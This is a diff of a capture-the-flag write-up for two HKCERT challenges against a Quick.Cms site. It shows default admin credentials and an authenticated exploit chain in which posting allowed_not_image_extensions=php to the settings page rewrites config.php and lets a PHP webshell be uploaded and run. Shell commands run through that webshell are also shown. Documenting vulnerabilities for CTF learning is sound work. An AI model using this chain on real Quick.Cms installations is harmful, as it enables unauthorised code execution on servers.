@@ -10,7 +10,7 @@ The system must be using something to host the website for the Upcoming Events..
 
 The challenge is located at the top-left corner of the room, on the right side of the map.
 
-![[Backup/WriteUps/HKCERT/final_submitted/image/writeup-1-location.png|416]]
+![alt text](image/writeup-1-location.png)
 *Figure 1: Challenge location in the room.*
 
 After loading in, we can see 2 posters of an event. To start, I got the idea from my teammate that we can get a devtool into the game. I used dnSpy (https://github.com/dnSpyEx/dnSpy) to do all the modding for this game.
@@ -33,7 +33,7 @@ Now we can take that token and open our devtool via
 http://127.0.0.1:[port]/devtools/inspector.html?ws=127.0.0.1:[port]/devtools/page/[token]
 ```
 
-![[Backup/WriteUps/HKCERT/final_submitted/image/writeup-1-frontpage.png|520]]
+![alt text](image/writeup-1-frontpage.png)
 *Figure 2: The Upcoming Events front page, opened through DevTools.*
 
 After opening it in the browser, we're greeted with the same posters we saw in the game. On one of the posters there's a QR code that links to a YouTube channel: https://www.youtube.com/@404-unauthorized. The channel itself has no videos or profile picture, but in the channel description there's an email:
@@ -54,6 +54,7 @@ for (const p of ['admin.php','admin/','database/','files/','files/backup/','robo
 
 The 2 that returned 200 were `admin.php` and `files/`.
 
+![alt text](image/writeup-1-paths.png)
 ![[Backup/WriteUps/HKCERT/final_submitted/image/writeup-1-paths.png|386]]
 *Figure 3: Path discovery results.*
 
@@ -63,7 +64,7 @@ From the page's HTML we can see the site is running Quick.Cms (the `generator` m
 location.href = '/admin.php'
 ```
 
-![[Backup/WriteUps/HKCERT/final_submitted/image/writeup-1-adminlogin.png|464]]
+![alt text](image/writeup-1-adminlogin.png)
 *Figure 4: Quick.Cms admin login page.*
 
 This is where the email from earlier becomes relevant. We don't know the password yet, so I tried the default Quick.Cms admin password, `admin`:
@@ -75,12 +76,12 @@ password: admin
 
 Which surprisingly worked on the first try (even though this would be the last thing that ever worked on the first try throughout the entire comp).
 
-![[Backup/WriteUps/HKCERT/final_submitted/image/writeup-1-dashboard.png|481]]
+![alt text](image/writeup-1-dashboard.png)
 *Figure 5: Admin dashboard after logging in.*
 
 After exploring the different tabs I head into the `Pages` tab. There we can open the Upcoming Events page and find the flag.
 
-![[Backup/WriteUps/HKCERT/final_submitted/image/writeup-1-flag.png|480]]
+![alt text](image/writeup-1-flag.png)
 *Figure 6: Flag hidden in the Upcoming Events page.*
 
 ```
@@ -89,22 +90,112 @@ hkcert26{L0gg3d_1n_as_Adm1n!_e79571331aaac7fa7d7a47426b9561ff}
 
 -------
 ## Part 2: Attack the CMS
-With admin access, you may be able to gain further access
+Continuing from previous challenge "Login As Admin". We are first presented with a homepage for Open Solution. After poking around, I noticed that we can't access outside links (e.g. go to support, see plugin extensions etc.) and that there are 3 possible forms of input:
+1. Add Page
+2. Add Slides
+3. Add Language pack
 
-Continuing from the previous challenge "Login As Admin". We now have access to the Quick.Cms admin panel (branded OpenSolution). After poking around, I noticed that we can't reach any outside links (support, plugin extensions, etc.) and that there are 3 ways to put content into the site:
-1. Pages (New page)
-2. Sliders (New slider)
-3. Languages (New language / upload a language pack)
+Judging from the achievement description I assume we need to some how get RCE or access the data base. My first initial idea was the Quick.Cms language pack authenticate exploit (CVE-2020-35754) and XSS (which did work but not the right exploit, I initially thought the thing might automatically give you an achievement). 
 
-Judging from the achievement description, I assumed we need to somehow get RCE or reach the database. My first ideas were the Quick.Cms authenticated language-pack exploit and stored XSS. Where the XSS did fire, but it wasn't the right direction for the solution (I initially thought triggering it might automatically give us the achievement). 
+However, when I was testing the XSS exploit I tested the "Add Page" upload file feature. I found that: 
+- Most file type such as: `.php`, `.phar`, `.phtml`. `.php5`, `.htaccess` were block and let to an upload failure ( all rejected with "Incorrect extension")
+- While files with obfuscating type ending with `.png` such as: `shell.php.png`uploaded fine, but it just gets served as a static image, so it never executes.
+This test might not be much but it shows that there maybe a configure that is blocking the site from accepting certain type of upload or perhaps and **extension allowlist**.
 
-While testing those, I played with the file-upload feature on a page. I found that executable types like `.php`, `.phar`, `.phtml`, `.php5`, and `.htaccess` were all blocked and failed to upload. But a double-extension name like `shell.php.png` uploaded fine. Though it just gets shown as a static image, so it won't execute. That alone wasn't the right direction, but it tells us the block might be an **extension allowlist**, which means there's probably a config value controlling it.
+### Checking the source
+So instead of working blind, I decided to download the source code for Quick.Cms V6.8 from it's site to see if there are anything we are missing. 
 
-So instead of working blind, I downloaded the Quick.Cms v6.8 source from its site and go through it to see what we were missing. I found that `templates/admin/settings.php` calls `saveVariables($_POST, 'database/config.php')` which overwrites any existing `$config['...']` line from arbitrary POST keys. This include the `allowed_not_image_extensions`. These values go through `changeSpecialChars` which encodes `|`, so we have to set a single extension `php`, not a pipe-separated list (learned that the hard way after the first run failed).
+I found the filter in `core/libraries/file-jobs.php`:
 
-From there, `/admin.php?p=ajax-files-upload&sFileName=<name>` -> `uploadFile()` now passes the extension check and writes the raw `php://input` body to `files/<name>.php`. Opening `/files/<name>.php` executes it, and we get RCE as `apache`.
+```php
+public function checkCorrectFile( $sName, $sSearch = 'jpg|jpeg|png|gif' ){
+    return preg_match( '/('.$sSearch.')/i', $this->getExtOfFile( $sName ) );
+}
+```
 
-Open the admin panel, then paste this into the DevTools console (the script fetches `/admin.php?p=settings` itself, so you just need to be on the site). I usually have to run it twice since the first run can fire before the settings change is saved:
+It just regex-matches the file's extension against a pipe-separated list. And `uploadFile()` in `core/files-admin.php` runs the uploaded name through that check against two config values before writing anything:
+
+```php
+if( $oIJ->checkCorrectFile( $sFileName, $config['allowed_not_image_extensions'] )
+ || $oIJ->checkCorrectFile( $sFileName, $config['allowed_image_extensions'] ) ){
+    $sFileNameNew = $oIJ->checkIsFile( $sFileName, 'files/' );
+    if( ... || file_put_contents( 'files/'.$sFileNameNew, file_get_contents( "php://input" ) ) ){
+        // ... "success"
+```
+
+So the entire logic is checking whether the extension match one of two allowlists pulled from `$config`? And by default those are:
+
+```php
+$config['allowed_image_extensions']     = 'jpg|jpeg|gif|png|webp';
+$config['allowed_not_image_extensions'] = 'pdf|swf|doc|txt|xls|ppt|rtf|odt|ods|odp|rar|zip|7z|bz2|tar|gz|tgz|arj|docx';
+```
+
+`php` isn't in either list, which is why every webshell I'd tried bounced. But look at what happens the instant the extension does pass `uploadFile()` drops straight into:
+
+```php
+file_put_contents( 'files/'.$sFileNameNew, file_get_contents( "php://input" ) )
+```
+
+It writes my raw request body to `files/<name>` under a name I control with no check on the contents. Put a `.php` name on it and Apache runs it. The whole thing comes down to the two allowlists. So the entire challenge becomes whether an admin change `allowed_not_image_extensions`?
+
+### config.php 
+
+Quick.Cms keeps all of its settings as plain PHP in `database/config.php`, one assignment per line:
+
+```php
+$config['allowed_not_image_extensions'] = 'pdf|swf|...';
+```
+
+That file is `require`d at the top of both `admin.php` and `index.php`, so whatever's in it is re-read on every request. Which means if I can change that one line, the next upload will use the new allowlist.
+
+The only thing that writes to `config.php` is the Settings page, and the way it does it is the actual bug. From `templates/admin/settings.php`:
+
+```php
+if( isset( $_POST['sOption'] ) ){
+    checkCsrfToken();
+    unset( $_POST['login_email'], $_POST['login_pass'] );
+    // ...
+    saveVariables( $_POST, $config['dir_database'].'config.php' );
+}
+```
+
+The important detail is that it hands the **entire `$_POST`** to `saveVariables()` not a whitelisted set of fields. That function (in `core/common-admin.php`) reads `config.php` line by line and, for every key I submitted, rewrites the matching assignment:
+
+```php
+foreach( $aForm as $sKey => $sValue ){
+    if( preg_match( '/'.$sVariable."\['".$sKey."'\] = /", $aFile[$i] ) && strstr( $aFile[$i], '=' ) ){
+        $sValue = changeSpecialChars( trim( str_replace(
+            Array( '\\', '"', "\n", "\r" ),
+            Array( '&#92;', '&quot;', '\n', '' ), $sValue ) ) );
+        $aFile[$i] = "\$".$sVariable."['".$sKey."'] = \"".$sValue."\"".$mEndOfLine;
+    }
+}
+```
+
+The settings UI only renders a handful of fields (email, password, start page), but `saveVariables()` will overwrite any existing `$config['...']` line as long as I send a POST key with that exact name. And nothing stops me from POSTing my own `allowed_not_image_extensions` field straight to the settings endpoint.
+### Putting the exploit together
+After hours of failing we finally have an actual plan (yay): 
+
+```
+POST allowed_not_image_extensions=php  ->  rewrites database/config.php
+  ->  next request re-reads config with php now allowed
+  ->  upload a .php webshell via ajax-files-upload
+  ->  RCE as apache
+```
+
+My first attempt set the value to a nice full list with`php|phtml|phar`. The save went through cleanly, but the upload still came back "Incorrect extension". The culprit is that `changeSpecialChars` call in the snippet above: it HTML-encodes special characters in the value, and that includes the pipe `|`. So `php|phtml|phar` in `config.php` looks something like `php&#124;phtml&#124;phar`. Now there's no OR anymore since it's one long literal string so`.php` matches nothing.
+
+The fix is to overwrite it with a **single** extension:
+
+```
+allowed_not_image_extensions=php
+```
+
+Now `checkCorrectFile` builds the regex `/(php)/i`, and `.php` finally matches. (I figured this out the hard way unfortunately)
+
+With `php` allowed, the upload endpoint does the rest for us. `GET /admin.php?p=ajax-files-upload&sFileName=<name>` -> `uploadFile()` now passes the extension check and writes the raw `php://input` body to `files/<name>`. Opening `/files/<name>` executes it, and we get RCE as `apache`.
+
+Paste this in the console `/admin.php?p=settings` (Might have to run it 2 times since the first run can fire the upload before the settings change is saved)
 
 ```
 (async () => {
@@ -124,8 +215,7 @@ Open the admin panel, then paste this into the DevTools console (the script fetc
   await run('id');
 })();
 ```
-
-![[Backup/WriteUps/HKCERT/final_submitted/image/writeup-2-getshell.png|317]]
+![alt text](image/writeup-2-getshell.png)
 *Figure 7: Webshell uploaded and `id` confirming RCE as apache.*
 
 We test the shell by listing the web root and the filesystem root:
@@ -133,7 +223,7 @@ We test the shell by listing the web root and the filesystem root:
 await run("ls -la / ..;")
 ```
 
-![[Backup/WriteUps/HKCERT/final_submitted/image/writeup-2-filelist.png|345]]
+![alt text](image/writeup-2-filelist.png)
 *Figure 8: Directory listing; `local.txt` sits at the filesystem root.*
 
 The file that stood out was `/local.txt` which we have read permission on, so we cat it out:
@@ -141,7 +231,7 @@ The file that stood out was `/local.txt` which we have read permission on, so we
 await run('cat /local.txt')
 ```
 
-![[Backup/WriteUps/HKCERT/final_submitted/image/writeup-2-flag.png|450]]
+![alt text](image/writeup-2-flag.png)
 *Figure 9: Reading the flag.*
 
 And we got the flag
